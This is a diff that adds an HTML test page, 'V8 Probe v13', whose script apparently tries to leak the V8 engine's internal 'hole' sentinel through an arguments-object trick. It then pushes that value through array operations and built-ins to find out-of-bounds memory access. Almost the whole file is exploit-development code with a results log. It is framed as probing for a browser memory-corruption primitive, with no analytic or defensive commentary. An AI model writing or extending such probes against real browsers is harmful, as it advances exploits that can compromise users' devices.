@@ -1,0 +1,53 @@
+<!DOCTYPE html>
+<html lang="zh-CN"><head><meta charset="UTF-8">
+<meta http-equiv="Cache-Control" content="no-store">
+<meta name="viewport" content="width=device-width,initial-scale=1.0">
+<title>V8 v13</title>
+<style>body{font-family:monospace;background:#0a0f14;color:#c0d8f0;padding:12px;margin:0;font-size:13px}
+pre{white-space:pre-wrap;word-break:break-all;line-height:1.5;margin:0}</style></head><body>
+<h3 style="color:#a0c4e8;font-size:15px">V8 Probe v13（hole 跳过语义 → 找 OOB）</h3>
+<pre id="out"></pre>
+<script>
+window.P = function(s){ try{ document.getElementById('out').textContent += s + "\n"; }catch(e){} };
+window.R = {};
+window.P('v13 START');
+try{
+  window.R.hole = (function(){
+    var sk=function(a,k,v){a[k]=v;};
+    for(var i=0;i<10;i++) sk(arguments,'foo',1);
+    sk([],0,1);
+    sk(arguments,arguments.length,1);
+    return arguments[arguments.length+1];
+  })();
+}catch(e){ window.P('LEAK ERR '+e.message); }
+window.P('hole ok=' + (window.R.hole !== undefined));
+var h = window.R.hole;
+
+function T(name, fn){ try{ window.P(name+' = '+fn()); }catch(e){ window.P(name+' ERR '+e.message); } }
+
+T('h String', function(){ return String(h); });
+T('h Number', function(){ return Number(h); });
+
+// 1) 把 hole 塞进 PACKED_DOUBLE 数组
+T('fill(hole) join', function(){ var a=[1.1,2.2,3.3,4.4]; a.fill(h); return 'len='+a.length+' join=['+a.join('|')+']'; });
+T('fill(hole) includes(1.1)', function(){ var a=[1.1,2.2,3.3,4.4]; a.fill(h); return a.includes(1.1); });
+T('fill(hole) indexOf(h)', function(){ var a=[1.1,2.2,3.3,4.4]; a.fill(h); return a.indexOf(h); });
+
+// 2) 直接 set hole 到元素
+T('set a[0]=h join', function(){ var a=[1.1,2.2,3.3,4.4]; a[0]=h; return 'len='+a.length+' join=['+a.join('|')+']'; });
+T('set a[0]=h mapkind?', function(){ var a=[1.1,2.2,3.3,4.4]; a[0]=h; return 'slice=['+a.slice().join('|')+'] concat=['+a.concat().join('|')+']'; });
+
+// 3) delete 造 hole
+T('delete a[0] then read', function(){ var a=[1.1,2.2,3.3,4.4]; delete a[0]; return 'a0='+String(a[0])+' len='+a.length+' join=['+a.join('|')+']'; });
+
+// 4) 用 hole 做 splice/concat/keys
+T('keys(hole array)', function(){ var a=[1.1,2.2,3.3,4.4]; a.fill(h); return Object.keys(a).join(','); });
+T('fill(h) then sort', function(){ var a=[3.3,1.1,2.2,4.4]; a.fill(h); return a.sort().join('|'); });
+T('fill(h) then reverse', function(){ var a=[1.1,2.2,3.3,4.4]; a.fill(h); return a.reverse().join('|')+' len='+a.length; });
+
+// 5) hole 作为参数进入各种内建
+T('Array.from(a with hole)', function(){ var a=[1.1,2.2,3.3,4.4]; a.fill(h); return JSON.stringify(Array.from(a)); });
+T('JSON.stringify(fill(h))', function(){ var a=[1.1,2.2,3.3,4.4]; a.fill(h); return JSON.stringify(a); });
+T('String(a fill h)', function(){ var a=[1.1,2.2,3.3,4.4]; a.fill(h); return String(a); });
+window.P('v13 DONE');
+</script></body></html>
